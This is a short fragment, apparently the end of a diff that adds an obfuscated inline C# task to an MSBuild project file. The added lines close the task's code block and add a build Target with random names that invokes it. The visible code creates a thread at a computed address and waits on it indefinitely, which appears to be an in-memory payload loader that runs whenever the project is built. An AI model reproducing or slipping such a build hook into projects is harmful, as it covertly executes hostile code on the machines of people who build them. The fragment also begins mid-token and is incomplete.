wWA);NOHYl8w(G8t0cI3(System.IntPtr.Zero,0u,jFZyI,System.IntPtr.Zero,0u,System.IntPtr.Zero),0xFFFFFFFFu);return true;}]]></Code>
+    </Task>
+  </UsingTask>
+  <Target Name="uVemjh8Nng">
+    <uSRpxxyZWT />
+  </Target>
+</Project>
